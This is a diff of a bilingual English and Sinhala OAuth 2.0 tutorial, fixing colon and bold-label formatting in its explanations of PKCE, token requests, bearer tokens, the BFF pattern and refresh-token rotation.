@@ -42,11 +42,11 @@ Valet key එකක් වගේ. ඒකෙන් car එක start කරලා 
 
 **How it works**
 
-- **OAuth 2.0 is delegated authorization::** a client gets limited access to a protected resource on behalf of its owner, without the owner’s credentials. Sharing passwords gives full access that can’t be taken back, and trains users to type passwords into other sites.
-- **The four roles (RFC 6749 §1.1)::** the resource owner (you), the client (Price Tracker), the authorization server (Shop Accounts: authenticates you, asks for consent, issues tokens) and the resource server (the Orders API: accepts access tokens).
-- **Scope:** names what’s being asked for: orders:read, not orders:write. RFC 9700 §2.3: tokens SHOULD carry the least privilege needed.
-- **OAuth is about access, not about who you are.:** Logging in with an identity on top of it is OpenID Connect (its own module).
-- **Not every app needs it.:** RFC 10017 §7.1: a first-party app on one domain can often use a plain session cookie; OAuth was made for third-party and federated access.
+- **OAuth 2.0 is delegated authorization:** a client gets limited access to a protected resource on behalf of its owner, without the owner’s credentials. Sharing passwords gives full access that can’t be taken back, and trains users to type passwords into other sites.
+- **The four roles (RFC 6749 §1.1):** the resource owner (you), the client (Price Tracker), the authorization server (Shop Accounts: authenticates you, asks for consent, issues tokens) and the resource server (the Orders API: accepts access tokens).
+- **Scope** names what’s being asked for: orders:read, not orders:write. RFC 9700 §2.3: tokens SHOULD carry the least privilege needed.
+- **OAuth is about access, not about who you are.** Logging in with an identity on top of it is OpenID Connect (its own module).
+- **Not every app needs it.** RFC 10017 §7.1: a first-party app on one domain can often use a plain session cookie; OAuth was made for third-party and federated access.
 
 **Example**
 
@@ -62,11 +62,11 @@ WWW-Authenticate: Bearer
 
 **මෙය වැඩ කරන හැටි**
 
-- **OAuth 2.0 කියන්නේ delegated authorization::** client එකකට protected resource එකකට, ඒකේ අයිතිකාරයා වෙනුවෙන්, අයිතිකාරයාගේ credentials නැතුව, සීමිත access එකක් ලැබෙනවා. Passwords share කරන එකෙන් ආපහු ගන්න බැරි සම්පූර්ණ access එකක් ලැබෙනවා, users ලා වෙන sites වල passwords type කරන්නත් පුරුදු වෙනවා.
-- **Roles හතර (RFC 6749 §1.1)::** resource owner (ඔයා), client (Price Tracker), authorization server (Shop Accounts: ඔයාව authenticate කරලා, consent අහලා, tokens දෙනවා) සහ resource server (Orders API: access tokens පිළිගන්නවා).
-- **Scope:** එකෙන් ඉල්ලන දේට නමක් දෙනවා: orders:read, orders:write නෙවෙයි. RFC 9700 §2.3: tokens වල අවශ්‍ය අවමම privilege එක තියෙන්න ඕනේ (SHOULD).
-- **OAuth කියන්නේ access ගැන, ඔයා කවුද කියන එක ගැන නෙවෙයි.:** ඒ උඩින් identity එකකින් login වෙන එක OpenID Connect (ඒකටම module එකක් තියෙනවා).
-- **හැම app එකකටම ඒක ඕනේ නැහැ.:** RFC 10017 §7.1: එක domain එකක තියෙන first-party app එකකට බොහෝ විට සාමාන්‍ය session cookie එකක් ඇති; OAuth හැදුවේ third-party සහ federated access වලට.
+- **OAuth 2.0 කියන්නේ delegated authorization:** client එකකට protected resource එකකට, ඒකේ අයිතිකාරයා වෙනුවෙන්, අයිතිකාරයාගේ credentials නැතුව, සීමිත access එකක් ලැබෙනවා. Passwords share කරන එකෙන් ආපහු ගන්න බැරි සම්පූර්ණ access එකක් ලැබෙනවා, users ලා වෙන sites වල passwords type කරන්නත් පුරුදු වෙනවා.
+- **Roles හතර (RFC 6749 §1.1):** resource owner (ඔයා), client (Price Tracker), authorization server (Shop Accounts: ඔයාව authenticate කරලා, consent අහලා, tokens දෙනවා) සහ resource server (Orders API: access tokens පිළිගන්නවා).
+- **Scope** එකෙන් ඉල්ලන දේට නමක් දෙනවා: orders:read, orders:write නෙවෙයි. RFC 9700 §2.3: tokens වල අවශ්‍ය අවමම privilege එක තියෙන්න ඕනේ (SHOULD).
+- **OAuth කියන්නේ access ගැන, ඔයා කවුද කියන එක ගැන නෙවෙයි.** ඒ උඩින් identity එකකින් login වෙන එක OpenID Connect (ඒකටම module එකක් තියෙනවා).
+- **හැම app එකකටම ඒක ඕනේ නැහැ.** RFC 10017 §7.1: එක domain එකක තියෙන first-party app එකකට බොහෝ විට සාමාන්‍ය session cookie එකක් ඇති; OAuth හැදුවේ third-party සහ federated access වලට.
 
 **උදාහරණය**
 
@@ -114,9 +114,9 @@ Price Tracker pass එක ඉල්ලන්න ඔයාව කඩේම front 
 
 **How it works**
 
-- **The authorization request (RFC 6749 §4.1.1, RFC 7636 §4.3):** is a browser navigation, so you log in on Shop Accounts’ own page, never on Price Tracker’s. It carries response_type=code (a code, not a token), client_id, redirect_uri, scope, state (a one-time random value bound to this browser) and code_challenge with code_challenge_method=S256.
-- **PKCE (RFC 7636)::** the client makes a random code_verifier of 43–128 characters (§4.1) and sends BASE64URL(SHA256(ASCII(code_verifier))) as the challenge (§4.2). RFC 9700 §2.1.1: public clients MUST use PKCE, and S256 is the only method that doesn’t expose the verifier; OAuth 2.1 removes plain.
-- **Exact matching::** RFC 9700 §2.1: authorization servers MUST compare redirect URIs by exact string match (localhost ports for native apps aside). Wildcards and prefixes have leaked codes to attacker-controlled pages.
+- **The authorization request (RFC 6749 §4.1.1, RFC 7636 §4.3)** is a browser navigation, so you log in on Shop Accounts’ own page, never on Price Tracker’s. It carries response_type=code (a code, not a token), client_id, redirect_uri, scope, state (a one-time random value bound to this browser) and code_challenge with code_challenge_method=S256.
+- **PKCE (RFC 7636):** the client makes a random code_verifier of 43–128 characters (§4.1) and sends BASE64URL(SHA256(ASCII(code_verifier))) as the challenge (§4.2). RFC 9700 §2.1.1: public clients MUST use PKCE, and S256 is the only method that doesn’t expose the verifier; OAuth 2.1 removes plain.
+- **Exact matching:** RFC 9700 §2.1: authorization servers MUST compare redirect URIs by exact string match (localhost ports for native apps aside). Wildcards and prefixes have leaked codes to attacker-controlled pages.
 
 **Example**
 
@@ -135,9 +135,9 @@ Host: accounts.shop.example
 
 **මෙය වැඩ කරන හැටි**
 
-- **Authorization request එක (RFC 6749 §4.1.1, RFC 7636 §4.3):** browser navigation එකක්, ඒ නිසා ඔයා login වෙන්නේ Shop Accounts ගේම page එකේ, කවදාවත් Price Tracker ගේ එකේ නෙවෙයි. ඒකේ response_type=code (token එකක් නෙවෙයි, code එකක්), client_id, redirect_uri, scope, state (මේ browser එකට බැඳුණු එක පාරක random value එකක්) සහ code_challenge_method=S256 එක්ක code_challenge එක තියෙනවා.
-- **PKCE (RFC 7636)::** client එක අකුරු 43–128 ක random code_verifier එකක් හදලා (§4.1), challenge එක විදිහට BASE64URL(SHA256(ASCII(code_verifier))) යවනවා (§4.2). RFC 9700 §2.1.1: public clients PKCE පාවිච්චි කරන්නම ඕනේ (MUST), verifier එක එළිදරව් නොකරන එකම method එක S256; OAuth 2.1 plain අයින් කරනවා.
-- **හරියටම ගැළපීම::** RFC 9700 §2.1: authorization servers redirect URIs සසඳන්න ඕනේ හරියටම string match එකකින් (MUST) (native apps වල localhost ports හැර). Wildcards සහ prefixes නිසා attacker ගේ pages වලට codes leak වෙලා තියෙනවා.
+- **Authorization request එක (RFC 6749 §4.1.1, RFC 7636 §4.3)** browser navigation එකක්, ඒ නිසා ඔයා login වෙන්නේ Shop Accounts ගේම page එකේ, කවදාවත් Price Tracker ගේ එකේ නෙවෙයි. ඒකේ response_type=code (token එකක් නෙවෙයි, code එකක්), client_id, redirect_uri, scope, state (මේ browser එකට බැඳුණු එක පාරක random value එකක්) සහ code_challenge_method=S256 එක්ක code_challenge එක තියෙනවා.
+- **PKCE (RFC 7636):** client එක අකුරු 43–128 ක random code_verifier එකක් හදලා (§4.1), challenge එක විදිහට BASE64URL(SHA256(ASCII(code_verifier))) යවනවා (§4.2). RFC 9700 §2.1.1: public clients PKCE පාවිච්චි කරන්නම ඕනේ (MUST), verifier එක එළිදරව් නොකරන එකම method එක S256; OAuth 2.1 plain අයින් කරනවා.
+- **හරියටම ගැළපීම:** RFC 9700 §2.1: authorization servers redirect URIs සසඳන්න ඕනේ හරියටම string match එකකින් (MUST) (native apps වල localhost ports හැර). Wildcards සහ prefixes නිසා attacker ගේ pages වලට codes leak වෙලා තියෙනවා.
 
 **උදාහරණය**
 
@@ -186,9 +186,9 @@ The bank asks you, not the shop, before it lets the shop take money.
 
 **How it works**
 
-- **Authentication happens only at the authorization server.:** How (password, passkey, multi-factor) is Shop Accounts’ business; the client never sees credentials. That’s why the password grant is gone (step 8).
-- **Consent:** shows the client’s name and the requested scopes. The server may grant fewer scopes than asked; the token response then lists the granted scope (RFC 6749 §5.1).
-- **Remembered consent::** many servers skip the screen next time for the same client and scopes, so the flow can finish in one quick redirect.
+- **Authentication happens only at the authorization server.** How (password, passkey, multi-factor) is Shop Accounts’ business; the client never sees credentials. That’s why the password grant is gone (step 8).
+- **Consent** shows the client’s name and the requested scopes. The server may grant fewer scopes than asked; the token response then lists the granted scope (RFC 6749 §5.1).
+- **Remembered consent:** many servers skip the screen next time for the same client and scopes, so the flow can finish in one quick redirect.
 
 **Example**
 
@@ -202,9 +202,9 @@ Price Tracker (pricetracker.example) wants to:
 
 **මෙය වැඩ කරන හැටි**
 
-- **Authentication වෙන්නේ authorization server එකේ විතරයි.:** කොහොමද (password, passkey, multi-factor) කියන එක Shop Accounts ගේ වැඩක්; client එක කවදාවත් credentials දකින්නේ නැහැ. Password grant එක නැති වුණේ ඒකයි (පියවර 8).
-- **Consent:** එකේ client එකේ නමයි ඉල්ලපු scopes ටයි පෙන්නනවා. Server එකට ඉල්ලපු ඒවට වඩා අඩු scopes දෙන්න පුළුවන්; එතකොට token response එකේ දීපු scope එක තියෙනවා (RFC 6749 §5.1).
-- **මතක තියාගත්තු consent::** ගොඩක් servers එකම client එකටයි scopes වලටයි ඊළඟ පාර screen එක skip කරනවා, ඒ නිසා flow එක එක ඉක්මන් redirect එකකින් ඉවර වෙන්න පුළුවන්.
+- **Authentication වෙන්නේ authorization server එකේ විතරයි.** කොහොමද (password, passkey, multi-factor) කියන එක Shop Accounts ගේ වැඩක්; client එක කවදාවත් credentials දකින්නේ නැහැ. Password grant එක නැති වුණේ ඒකයි (පියවර 8).
+- **Consent** එකේ client එකේ නමයි ඉල්ලපු scopes ටයි පෙන්නනවා. Server එකට ඉල්ලපු ඒවට වඩා අඩු scopes දෙන්න පුළුවන්; එතකොට token response එකේ දීපු scope එක තියෙනවා (RFC 6749 §5.1).
+- **මතක තියාගත්තු consent:** ගොඩක් servers එකම client එකටයි scopes වලටයි ඊළඟ පාර screen එක skip කරනවා, ඒ නිසා flow එක එක ඉක්මන් redirect එකකින් ඉවර වෙන්න පුළුවන්.
 
 **උදාහරණය**
 
@@ -248,10 +248,10 @@ Desk එක පොඩි claim ticket එකක් එක්ක ඔයාව ආ
 
 **How it works**
 
-- **The authorization response (RFC 6749 §4.1.2):** goes to the exact redirect_uri, with code and the unchanged state.
-- **The code is short-lived and single-use::** it MUST expire shortly (a maximum of 10 minutes is RECOMMENDED) and the client MUST NOT use it twice.
-- **CSRF::** clients MUST stop an attacker from feeding their own code into your session (RFC 9700 §2.1). A one-time state bound to the browser does it; PKCE does it too, if the client has made sure the server supports PKCE (§4.7.1). Keeping state is still common, and it can carry where to go back to in the app.
-- **The code travels in a URL,:** which is why it’s useless on its own (scenario “A stolen authorization code”).
+- **The authorization response (RFC 6749 §4.1.2)** goes to the exact redirect_uri, with code and the unchanged state.
+- **The code is short-lived and single-use:** it MUST expire shortly (a maximum of 10 minutes is RECOMMENDED) and the client MUST NOT use it twice.
+- **CSRF:** clients MUST stop an attacker from feeding their own code into your session (RFC 9700 §2.1). A one-time state bound to the browser does it; PKCE does it too, if the client has made sure the server supports PKCE (§4.7.1). Keeping state is still common, and it can carry where to go back to in the app.
+- **The code travels in a URL,** which is why it’s useless on its own (scenario “A stolen authorization code”).
 
 **Example**
 
@@ -264,10 +264,10 @@ Location: https://pricetracker.example/callback?code=SplxlOBeZQQYbYS6WxSbIA&stat
 
 **මෙය වැඩ කරන හැටි**
 
-- **Authorization response එක (RFC 6749 §4.1.2):** code එකයි වෙනස් නොවුණ state එකයි එක්ක හරියටම redirect_uri එකට යනවා.
-- **Code එක කෙටි කාලෙකට, එක පාරකට විතරයි::** ඒක ඉක්මනට expire වෙන්නම ඕනේ (MUST) (උපරිම විනාඩි 10 ක් RECOMMENDED), client එක ඒක දෙපාරක් පාවිච්චි කරන්න බැහැ (MUST NOT).
-- **CSRF::** attacker කෙනෙක් තමන්ගේ code එක ඔයාගේ session එකට දාන එක clients නවත්තන්නම ඕනේ (MUST) (RFC 9700 §2.1). Browser එකට බැඳුණු එක පාරක state එකකින් ඒක වෙනවා; server එක PKCE support කරනවා කියලා client එක තහවුරු කරගෙන නම් PKCE එකෙනුත් ඒක වෙනවා (§4.7.1). state තියාගන්න එක තාමත් සාමාන්‍යයි, app එකේ ආපහු යන්න ඕනේ තැනත් ඒකේ යවන්න පුළුවන්.
-- **Code එක යන්නේ URL එකක,:** ඒ නිසයි ඒක තනියම වැඩක් නැත්තේ (scenario “හොරකම් කරපු authorization code එකක්”).
+- **Authorization response එක (RFC 6749 §4.1.2)** code එකයි වෙනස් නොවුණ state එකයි එක්ක හරියටම redirect_uri එකට යනවා.
+- **Code එක කෙටි කාලෙකට, එක පාරකට විතරයි:** ඒක ඉක්මනට expire වෙන්නම ඕනේ (MUST) (උපරිම විනාඩි 10 ක් RECOMMENDED), client එක ඒක දෙපාරක් පාවිච්චි කරන්න බැහැ (MUST NOT).
+- **CSRF:** attacker කෙනෙක් තමන්ගේ code එක ඔයාගේ session එකට දාන එක clients නවත්තන්නම ඕනේ (MUST) (RFC 9700 §2.1). Browser එකට බැඳුණු එක පාරක state එකකින් ඒක වෙනවා; server එක PKCE support කරනවා කියලා client එක තහවුරු කරගෙන නම් PKCE එකෙනුත් ඒක වෙනවා (§4.7.1). state තියාගන්න එක තාමත් සාමාන්‍යයි, app එකේ ආපහු යන්න ඕනේ තැනත් ඒකේ යවන්න පුළුවන්.
+- **Code එක යන්නේ URL එකක,** ඒ නිසයි ඒක තනියම වැඩක් නැත්තේ (scenario “හොරකම් කරපු authorization code එකක්”).
 
 **උදාහරණය**
 
@@ -310,10 +310,10 @@ Parcel locker එකක් වගේ: text message එකෙන් මොන loc
 
 **How it works**
 
-- **The token request (RFC 6749 §4.1.3, RFC 7636 §4.5):** is a back-channel POST with grant_type=authorization_code, the code, client_id, the redirect_uri (required in OAuth 2.0 if it was in the authorization request; OAuth 2.1 drops it, §10.2) and the code_verifier.
-- **The server checks:** BASE64URL-ENCODE(SHA256(ASCII(code_verifier))) == code_challenge; if not, it MUST answer invalid_grant (RFC 7636 §4.6). It also MUST NOT accept a verifier for a code that had no challenge, so PKCE can’t be switched off (RFC 9700 §4.8).
-- **A public client:** (code in a browser) can’t keep a secret, so it has no client authentication; PKCE is what ties the code to it. A confidential client (a server, like the BFF in step 7) also authenticates itself.
-- **The response (RFC 6749 §5.1)::** access_token, token_type (Bearer), expires_in, and optionally refresh_token and scope. It’s sent with Cache-Control: no-store.
+- **The token request (RFC 6749 §4.1.3, RFC 7636 §4.5)** is a back-channel POST with grant_type=authorization_code, the code, client_id, the redirect_uri (required in OAuth 2.0 if it was in the authorization request; OAuth 2.1 drops it, §10.2) and the code_verifier.
+- **The server checks** BASE64URL-ENCODE(SHA256(ASCII(code_verifier))) == code_challenge; if not, it MUST answer invalid_grant (RFC 7636 §4.6). It also MUST NOT accept a verifier for a code that had no challenge, so PKCE can’t be switched off (RFC 9700 §4.8).
+- **A public client** (code in a browser) can’t keep a secret, so it has no client authentication; PKCE is what ties the code to it. A confidential client (a server, like the BFF in step 7) also authenticates itself.
+- **The response (RFC 6749 §5.1):** access_token, token_type (Bearer), expires_in, and optionally refresh_token and scope. It’s sent with Cache-Control: no-store.
 
 **Example**
 
@@ -339,10 +339,10 @@ Cache-Control: no-store
 
 **මෙය වැඩ කරන හැටි**
 
-- **Token request එක (RFC 6749 §4.1.3, RFC 7636 §4.5):** grant_type=authorization_code, code එක, client_id, redirect_uri (authorization request එකේ තිබ්බා නම් OAuth 2.0 වල ඕනේ; OAuth 2.1 ඒක අයින් කරනවා, §10.2) සහ code_verifier එක එක්ක back-channel POST එකක්.
-- **Server එක check කරනවා:** BASE64URL-ENCODE(SHA256(ASCII(code_verifier))) == code_challenge; නැත්නම් ඒක invalid_grant කියලා උත්තර දෙන්නම ඕනේ (MUST) (RFC 7636 §4.6). Challenge එකක් නැති code එකකට verifier එකක් පිළිගන්නත් බැහැ (MUST NOT), ඒ නිසා PKCE off කරන්න බැහැ (RFC 9700 §4.8).
-- **Public client එකකට:** (browser එකේ code) secret එකක් තියාගන්න බැහැ, ඒ නිසා ඒකට client authentication නැහැ; code එක ඒකට බඳින්නේ PKCE. Confidential client එකක් (පියවර 7 එකේ BFF එක වගේ server එකක්) තමන්වත් authenticate කරනවා.
-- **Response එක (RFC 6749 §5.1)::** access_token, token_type (Bearer), expires_in, සහ ඕනේ නම් refresh_token සහ scope. ඒක Cache-Control: no-store එක්ක යවනවා.
+- **Token request එක (RFC 6749 §4.1.3, RFC 7636 §4.5)** grant_type=authorization_code, code එක, client_id, redirect_uri (authorization request එකේ තිබ්බා නම් OAuth 2.0 වල ඕනේ; OAuth 2.1 ඒක අයින් කරනවා, §10.2) සහ code_verifier එක එක්ක back-channel POST එකක්.
+- **Server එක check කරනවා** BASE64URL-ENCODE(SHA256(ASCII(code_verifier))) == code_challenge; නැත්නම් ඒක invalid_grant කියලා උත්තර දෙන්නම ඕනේ (MUST) (RFC 7636 §4.6). Challenge එකක් නැති code එකකට verifier එකක් පිළිගන්නත් බැහැ (MUST NOT), ඒ නිසා PKCE off කරන්න බැහැ (RFC 9700 §4.8).
+- **Public client එකකට** (browser එකේ code) secret එකක් තියාගන්න බැහැ, ඒ නිසා ඒකට client authentication නැහැ; code එක ඒකට බඳින්නේ PKCE. Confidential client එකක් (පියවර 7 එකේ BFF එක වගේ server එකක්) තමන්වත් authenticate කරනවා.
+- **Response එක (RFC 6749 §5.1):** access_token, token_type (Bearer), expires_in, සහ ඕනේ නම් refresh_token සහ scope. ඒක Cache-Control: no-store එක්ක යවනවා.
 
 **උදාහරණය**
 
@@ -398,11 +398,11 @@ Festival එකක wristband එකකින් යන්න පුළුවන�
 
 **How it works**
 
-- **Bearer tokens:** go in the Authorization header (RFC 6750 §2.1). Whoever holds one can use it, so it must be kept secret. They SHOULD NOT go in page URLs (§5.3), and OAuth 2.1 drops the query-string option altogether.
-- **The resource server MUST check:** that the token hasn’t expired and was issued with the right scope for this resource (OAuth 2.1 §5.2). It checks it either by asking the authorization server (introspection, RFC 7662) or by verifying a signed, self-contained token such as a JWT (RFC 9068; JWT internals are their own module).
-- **Audience::** RFC 9700 §2.3: tokens SHOULD be restricted to one API, and the API MUST refuse tokens that weren’t meant for it, so a token leaked from another API can’t be replayed here.
-- **Errors (RFC 6750 §3.1)::** invalid_token → 401 (expired, revoked, bad), and insufficient_scope → 403.
-- **Sender-constrained tokens:** (DPoP, mutual TLS) bind a token to a key the client holds, so a stolen one is useless; RFC 9700 §2.2.1 says they SHOULD be used (their own topic).
+- **Bearer tokens** go in the Authorization header (RFC 6750 §2.1). Whoever holds one can use it, so it must be kept secret. They SHOULD NOT go in page URLs (§5.3), and OAuth 2.1 drops the query-string option altogether.
+- **The resource server MUST check** that the token hasn’t expired and was issued with the right scope for this resource (OAuth 2.1 §5.2). It checks it either by asking the authorization server (introspection, RFC 7662) or by verifying a signed, self-contained token such as a JWT (RFC 9068; JWT internals are their own module).
+- **Audience:** RFC 9700 §2.3: tokens SHOULD be restricted to one API, and the API MUST refuse tokens that weren’t meant for it, so a token leaked from another API can’t be replayed here.
+- **Errors (RFC 6750 §3.1):** invalid_token → 401 (expired, revoked, bad), and insufficient_scope → 403.
+- **Sender-constrained tokens** (DPoP, mutual TLS) bind a token to a key the client holds, so a stolen one is useless; RFC 9700 §2.2.1 says they SHOULD be used (their own topic).
 
 **Example**
 
@@ -421,11 +421,11 @@ Content-Type: application/json
 
 **මෙය වැඩ කරන හැටි**
 
-- **Bearer tokens:** යන්නේ Authorization header එකේ (RFC 6750 §2.1). ඒක අතේ තියෙන ඕනම කෙනෙක්ට ඒක පාවිච්චි කරන්න පුළුවන්, ඒ නිසා ඒක රහසිගතව තියාගන්න ඕනේ. ඒවා page URLs වල යවන්න හොඳ නැහැ (SHOULD NOT) (§5.3), OAuth 2.1 query-string option එකම අයින් කරනවා.
-- **Resource server එක check කරන්නම ඕනේ (MUST):** token එක expire වෙලා නැද්ද, මේ resource එකට හරි scope එක එක්කද දුන්නේ කියලා (OAuth 2.1 §5.2). ඒක check කරන්නේ authorization server එකෙන් අහලා (introspection, RFC 7662), නැත්නම් JWT වගේ signed, self-contained token එකක් verify කරලා (RFC 9068; JWT ඇතුළත ඒකටම module එකක්).
-- **Audience::** RFC 9700 §2.3: tokens එක API එකකට සීමා කරන්න ඕනේ (SHOULD), API එක තමන්ට හදපු නැති tokens ප්‍රතික්ෂේප කරන්නම ඕනේ (MUST), ඒ නිසා වෙන API එකකින් leak වුණ token එකක් මෙතන replay කරන්න බැහැ.
-- **Errors (RFC 6750 §3.1)::** invalid_token → 401 (expire වෙලා, revoke කරලා, නරක), insufficient_scope → 403.
-- **Sender-constrained tokens:** (DPoP, mutual TLS) token එකක් client ළඟ තියෙන key එකකට බඳිනවා, ඒ නිසා හොරකම් කරපු එකක් වැඩක් නැහැ; RFC 9700 §2.2.1 කියනවා ඒවා පාවිච්චි කරන්න ඕනේ කියලා (SHOULD) (ඒකටම topic එකක්).
+- **Bearer tokens** යන්නේ Authorization header එකේ (RFC 6750 §2.1). ඒක අතේ තියෙන ඕනම කෙනෙක්ට ඒක පාවිච්චි කරන්න පුළුවන්, ඒ නිසා ඒක රහසිගතව තියාගන්න ඕනේ. ඒවා page URLs වල යවන්න හොඳ නැහැ (SHOULD NOT) (§5.3), OAuth 2.1 query-string option එකම අයින් කරනවා.
+- **Resource server එක check කරන්නම ඕනේ (MUST)** token එක expire වෙලා නැද්ද, මේ resource එකට හරි scope එක එක්කද දුන්නේ කියලා (OAuth 2.1 §5.2). ඒක check කරන්නේ authorization server එකෙන් අහලා (introspection, RFC 7662), නැත්නම් JWT වගේ signed, self-contained token එකක් verify කරලා (RFC 9068; JWT ඇතුළත ඒකටම module එකක්).
+- **Audience:** RFC 9700 §2.3: tokens එක API එකකට සීමා කරන්න ඕනේ (SHOULD), API එක තමන්ට හදපු නැති tokens ප්‍රතික්ෂේප කරන්නම ඕනේ (MUST), ඒ නිසා වෙන API එකකින් leak වුණ token එකක් මෙතන replay කරන්න බැහැ.
+- **Errors (RFC 6750 §3.1):** invalid_token → 401 (expire වෙලා, revoke කරලා, නරක), insufficient_scope → 403.
+- **Sender-constrained tokens** (DPoP, mutual TLS) token එකක් client ළඟ තියෙන key එකකට බඳිනවා, ඒ නිසා හොරකම් කරපු එකක් වැඩක් නැහැ; RFC 9700 §2.2.1 කියනවා ඒවා පාවිච්චි කරන්න ඕනේ කියලා (SHOULD) (ඒකටම topic එකක්).
 
 **උදාහරණය**
 
@@ -476,11 +476,11 @@ Hotel එකක් ඔයාගේ passport එක safe එකේ තියල�
 
 **How it works**
 
-- **RFC 10017 §6 ranks three patterns, in decreasing order of security::** 1. Backend for Frontend (BFF): a backend is the confidential client, keeps the tokens and forwards every API call; the browser never sees a token. 2. Token-mediating backend: a backend gets the tokens but hands the access token to the browser, which calls APIs directly. 3. Browser-based client: everything happens in the browser (chapter 2).
-- **The BFF’s cookie (§6.1.3.2)::** Secure and HttpOnly MUST be set; SameSite=Strict, Path=/ and a __Host-Http- name SHOULD be. HttpOnly means no script, including an injected one, can read it.
-- **What it doesn’t stop::** injected script can still make requests through the page while it’s open, and the BFF will add the token to them (§5.1.4). It can’t take the tokens away and use them later from elsewhere.
-- **Same name, different job::** the Backend for Frontend module’s BFF shapes data for one front end; this BFF exists to hold OAuth tokens. One backend can do both.
-- **OpenID Connect:** fits on top: with scope=openid the BFF also gets an ID token telling it who logged in (§6.1.2.4; its own module). This step skips the redirects through the browser: they’re the same as chapter 2, now ending at the BFF.
+- **RFC 10017 §6 ranks three patterns, in decreasing order of security:** 1. Backend for Frontend (BFF): a backend is the confidential client, keeps the tokens and forwards every API call; the browser never sees a token. 2. Token-mediating backend: a backend gets the tokens but hands the access token to the browser, which calls APIs directly. 3. Browser-based client: everything happens in the browser (chapter 2).
+- **The BFF’s cookie (§6.1.3.2):** Secure and HttpOnly MUST be set; SameSite=Strict, Path=/ and a __Host-Http- name SHOULD be. HttpOnly means no script, including an injected one, can read it.
+- **What it doesn’t stop:** injected script can still make requests through the page while it’s open, and the BFF will add the token to them (§5.1.4). It can’t take the tokens away and use them later from elsewhere.
+- **Same name, different job:** the Backend for Frontend module’s BFF shapes data for one front end; this BFF exists to hold OAuth tokens. One backend can do both.
+- **OpenID Connect** fits on top: with scope=openid the BFF also gets an ID token telling it who logged in (§6.1.2.4; its own module). This step skips the redirects through the browser: they’re the same as chapter 2, now ending at the BFF.
 
 **Example**
 
@@ -498,11 +498,11 @@ Cookie: __Host-Http-session=6f1c…
 
 **මෙය වැඩ කරන හැටි**
 
-- **RFC 10017 §6 patterns තුනක් ආරක්ෂාව අඩු වෙන පිළිවෙළට පෙළගස්වනවා::** 1. Backend for Frontend (BFF): backend එකක් confidential client එක වෙලා, tokens තියාගෙන, හැම API call එකක්ම forward කරනවා; browser එක කවදාවත් token එකක් දකින්නේ නැහැ. 2. Token-mediating backend: backend එකක් tokens අරගෙන access token එක browser එකට දෙනවා, browser එක APIs වලට කෙලින්ම call කරනවා. 3. Browser-based client: හැමදේම වෙන්නේ browser එකේ (2 වෙනි පරිච්ඡේදය).
-- **BFF එකේ cookie එක (§6.1.3.2)::** Secure සහ HttpOnly set කරන්නම ඕනේ (MUST); SameSite=Strict, Path=/ සහ __Host-Http- නමක් තියෙන්න ඕනේ (SHOULD). HttpOnly කියන්නේ inject කරපු එකක් ඇතුළුව කිසිම script එකකට ඒක කියවන්න බැහැ කියන එක.
-- **ඒක නවත්තන්නේ නැති දේ::** page එක open කරලා තියෙද්දී inject කරපු script එකකට page එක හරහා requests යවන්න තාමත් පුළුවන්, BFF එක ඒවාටත් token එක දානවා (§5.1.4). ඒකට tokens අරගෙන ගිහින් පස්සේ වෙන තැනක ඉඳන් පාවිච්චි කරන්න බැහැ.
-- **එකම නම, වෙනස් වැඩේ::** Backend for Frontend module එකේ BFF එක එක front end එකකට data හැඩගස්වනවා; මේ BFF එක තියෙන්නේ OAuth tokens තියාගන්න. එක backend එකකට දෙකම කරන්න පුළුවන්.
-- **OpenID Connect:** මේ උඩින් ගැළපෙනවා: scope=openid එක්ක BFF එකට කවුද login වුණේ කියලා කියන ID token එකකුත් ලැබෙනවා (§6.1.2.4; ඒකටම module එකක්). මේ පියවර browser එක හරහා යන redirects පෙන්නන්නේ නැහැ: ඒවා 2 වෙනි පරිච්ඡේදයේ වගේමයි, දැන් ඉවර වෙන්නේ BFF එකේ.
+- **RFC 10017 §6 patterns තුනක් ආරක්ෂාව අඩු වෙන පිළිවෙළට පෙළගස්වනවා:** 1. Backend for Frontend (BFF): backend එකක් confidential client එක වෙලා, tokens තියාගෙන, හැම API call එකක්ම forward කරනවා; browser එක කවදාවත් token එකක් දකින්නේ නැහැ. 2. Token-mediating backend: backend එකක් tokens අරගෙන access token එක browser එකට දෙනවා, browser එක APIs වලට කෙලින්ම call කරනවා. 3. Browser-based client: හැමදේම වෙන්නේ browser එකේ (2 වෙනි පරිච්ඡේදය).
+- **BFF එකේ cookie එක (§6.1.3.2):** Secure සහ HttpOnly set කරන්නම ඕනේ (MUST); SameSite=Strict, Path=/ සහ __Host-Http- නමක් තියෙන්න ඕනේ (SHOULD). HttpOnly කියන්නේ inject කරපු එකක් ඇතුළුව කිසිම script එකකට ඒක කියවන්න බැහැ කියන එක.
+- **ඒක නවත්තන්නේ නැති දේ:** page එක open කරලා තියෙද්දී inject කරපු script එකකට page එක හරහා requests යවන්න තාමත් පුළුවන්, BFF එක ඒවාටත් token එක දානවා (§5.1.4). ඒකට tokens අරගෙන ගිහින් පස්සේ වෙන තැනක ඉඳන් පාවිච්චි කරන්න බැහැ.
+- **එකම නම, වෙනස් වැඩේ:** Backend for Frontend module එකේ BFF එක එක front end එකකට data හැඩගස්වනවා; මේ BFF එක තියෙන්නේ OAuth tokens තියාගන්න. එක backend එකකට දෙකම කරන්න පුළුවන්.
+- **OpenID Connect** මේ උඩින් ගැළපෙනවා: scope=openid එක්ක BFF එකට කවුද login වුණේ කියලා කියන ID token එකකුත් ලැබෙනවා (§6.1.2.4; ඒකටම module එකක්). මේ පියවර browser එක හරහා යන redirects පෙන්නන්නේ නැහැ: ඒවා 2 වෙනි පරිච්ඡේදයේ වගේමයි, දැන් ඉවර වෙන්නේ BFF එකේ.
 
 **උදාහරණය**
 
@@ -550,10 +550,10 @@ Pool එකේ දවසේ ticket එකක් වගේ: හැම පාර�
 
 **How it works**
 
-- **Refreshing (RFC 6749 §6)::** grant_type=refresh_token at the token endpoint. The BFF is a confidential client, so it also authenticates itself (RFC 10017 §6.1.2.2).
-- **Public clients need more,:** because their refresh tokens are bearer tokens a script could steal. The authorization server (RFC 9700 §2.2.2, RFC 10017 §6.3.2.3) MUST rotate refresh tokens on each use or sender-constrain them; with rotation, if both the attacker and the app use the same token, the server sees the reuse and revokes the whole chain (RFC 9700 §4.14.2).
-- **A maximum lifetime::** the server MUST set one (or an idle expiry), and MUST NOT let rotation stretch it. With 10-minute access tokens and an 8-hour refresh token, the second refresh token lasts 7 h 50 min, and after 8 hours the user logs in again.
